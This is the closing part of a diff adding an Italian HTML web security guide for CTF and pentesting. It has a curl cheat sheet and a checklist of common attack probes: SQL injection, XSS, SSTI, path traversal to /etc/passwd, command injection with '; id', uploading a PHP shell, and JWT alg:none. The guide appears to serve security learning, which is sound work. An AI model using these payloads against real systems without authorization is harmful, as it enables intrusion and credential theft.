+        <div class="cheat-item"><div class="cheat-cmd">curl -L URL</div><div class="cheat-desc">Segui redirect</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -v URL</div><div class="cheat-desc">Verbose (headers completi)</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -k URL</div><div class="cheat-desc">Ignora SSL errors</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -x http://127.0.0.1:8080 URL</div><div class="cheat-desc">Via Burp proxy</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -H "X-Forwarded-For: 127.0.0.1" URL</div><div class="cheat-desc">Spoof IP</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl --data-urlencode "q=hello world" URL</div><div class="cheat-desc">URL encode automatico</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -F "file=@shell.php" URL</div><div class="cheat-desc">File upload</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -s URL | grep flag</div><div class="cheat-desc">Silent + grep</div></div>
+    </div>
+
+    <div class="highlight-box">
+        <h4 style="color: var(--accent-blue); margin-top: 0;">🎯 Checklist "Ho un sito CTF, che faccio?"</h4>
+        <ol>
+            <li>✅ <strong>View Source</strong> + DevTools Network + Storage → commenti, cookie, JS</li>
+            <li>✅ <span class="il">/robots.txt</span>, <span class="il">/.git/</span>, <span class="il">/.env</span>, <span class="il">/sitemap.xml</span></li>
+            <li>✅ <strong>Headers</strong> → Server version, X-Powered-By, cookie flags</li>
+            <li>✅ <strong>Directory bruteforce</strong> → gobuster/ffuf con wordlist comune</li>
+            <li>✅ In ogni input: testa <span class="il">' " {{ }} $() ; | &lt; ></span></li>
+            <li>✅ <strong>SQLi</strong>: <span class="il">' OR 1=1-- -</span> nel login, parametri URL, cookie</li>
+            <li>✅ <strong>XSS</strong>: <span class="il">&lt;script&gt;alert(1)&lt;/script&gt;</span> in search, commenti, profile</li>
+            <li>✅ <strong>SSTI</strong>: <span class="il">{{7*7}}</span> in qualsiasi campo riflesso</li>
+            <li>✅ <strong>LFI</strong>: <span class="il">../../../../etc/passwd</span> in parametri <span class="il">file=</span>, <span class="il">page=</span>, <span class="il">template=</span></li>
+            <li>✅ <strong>Command Injection</strong>: <span class="il">; id</span> in ping, lookup, o qualsiasi form che "esegue"</li>
+            <li>✅ <strong>JWT</strong>: decodifica il token, prova alg:none, brute-force secret</li>
+            <li>✅ <strong>Cookie/Session</strong>: modifica role, is_admin, base64 decode, type juggling</li>
+            <li>✅ <strong>IDOR</strong>: cambia gli ID numerici nelle URL e nei body JSON</li>
+            <li>✅ <strong>File upload</strong>: prova a uploadare PHP con bypass estensione/content-type</li>
+        </ol>
+    </div>
+</section>
+
+</main>
+
+<footer>
+    <p>🌐 Web Security — Guida Completa per CTF & Pentesting</p>
+    <p style="margin-top:6px;font-size:.82em;">SQLi · XSS · CMDi · LFI/RFI · SSTI · XXE · SSRF · JWT · IDOR · File Upload · NoSQLi · Race Conditions</p>
+</footer>
+
+</body>
+</html>
